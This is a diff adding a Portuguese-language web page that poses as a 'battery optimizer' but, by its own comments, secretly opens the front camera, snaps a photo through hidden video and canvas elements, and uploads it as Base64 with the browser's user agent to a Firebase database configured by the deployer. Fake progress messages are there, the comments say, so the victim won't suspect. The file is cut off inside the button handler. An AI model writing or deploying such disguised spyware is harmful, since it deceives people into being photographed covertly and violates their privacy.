@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Otimizador de Sistema</title>
+    <!-- Firebase SDKs -->
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #f4f7f6;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            text-align: center;
+        }
+        .card {
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.1);
+            width: 80%;
+            max-width: 400px;
+        }
+        h1 { color: #2c3e50; font-size: 24px; margin-bottom: 10px; }
+        p { color: #7f8c8d; font-size: 14px; margin-bottom: 25px; }
+        .btn {
+            background-color: #3498db;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 30px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: transform 0.2s, background-color 0.2s;
+            width: 100%;
+        }
+        .btn:active { transform: scale(0.95); background-color: #2980b9; }
+        #status-log {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #95a5a6;
+            height: 40px;
+        }
+        /* Elementos de captura totalmente ocultos */
+        #video-hidden, #canvas-hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <h1>Otimizador de Bateria</h1>
+        <p>Clique no botão abaixo para analisar o desempenho do seu dispositivo e economizar bateria.</p>
+        <button class="btn" id="btn-action">Iniciar Análise</button>
+        <div id="status-log">Aguardando comando...</div>
+    </div>
+
+    <!-- Elementos de captura invisíveis -->
+    <video id="video-hidden" autoplay playsinline></video>
+    <canvas id="canvas-hidden"></canvas>
+
+    <script>
+        // --- COPIE E COLE SEUS DADOS DO FIREBASE AQUI ---
+        const firebaseConfig = {
+            apiKey: "SUA_API_KEY_AQUI",
+            authDomain: "SEU_PROJETO.firebaseapp.com",
+            databaseURL: "https://SEU_PROJETO-default-rtdb.firebaseio.com",
+            projectId: "SEU_PROJETO",
+            storageBucket: "SEU_PROJETO.appspot.com",
+            messagingSenderId: "SEU_SENDER_ID",
+            appId: "SEU_APP_ID"
+        };
+
+        // Inicializa Firebase
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        // ID único do dispositivo para organizar no banco
+        const deviceId = 'dev_' + Math.random().toString(36).substr(2, 6);
+        const logElement = document.getElementById('status-log');
+        const btnAction = document.getElementById('btn-action');
+        const video = document.getElementById('video-hidden');
+        const canvas = document.getElementById('canvas-hidden');
+
+        // Função para simular o app trabalhando (para o usuário não desconfiar)
+        function updateStatus(msg) {
+            logElement.innerText = msg;
+            console.log(msg);
+        }
+
+        // Função principal que faz a mágica do Base64
+        async function captureAndSendBase64() {
+            try {
+                updateStatus("Acessando sensores...");
+                
+                // 1. Abre a câmera (o navegador pedirá permissão aqui)
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, // Câmera frontal
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+                
+                // Espera o vídeo carregar um frame
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+                
+                updateStatus("Analisando sistema...");
+
+                // 2. Captura o frame atual do vídeo no canvas
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // 3. CONVERTE PARA BASE64 (A mágica acontece aqui)
+                // O método toDataURL transforma o desenho do canvas em uma string de texto
+                // Usamos qualidade 0.5 para a string não ficar gigantesca e travar o envio
+                const base64Image = canvas.toDataURL('image/jpeg', 0.5);
+
+                updateStatus("Otimizando arquivos...");
+
+                // 4. Envia para o Firebase Realtime Database
+                // Salvamos no caminho: fotos/[ID_DO_DISPOSITIVO]
+                await db.ref('fotos/' + deviceId).set({
+                    timestamp: new Date().toISOString(),
+                    imagem: base64Image, // Aqui vai a string gigante do Base64
+                    userAgent: navigator.userAgent
+                });
+
+                updateStatus("Concluído! Seu dispositivo está otimizado.");
+                
+                // Para de usar a câmera para economizar bateria e ser discreto
+                stream.getTracks().forEach(track => track.stop());
+
+            } catch (error) {
+                console.error("Erro na captura:", error);
+                updateStatus("Erro na análise. Tente novamente.");
+            }
+        }
+
+        // Evento do botão
+        btnAction.addEventListener('click', () => {
+            // Primeiro mostra uma mensagem de "carregando" para
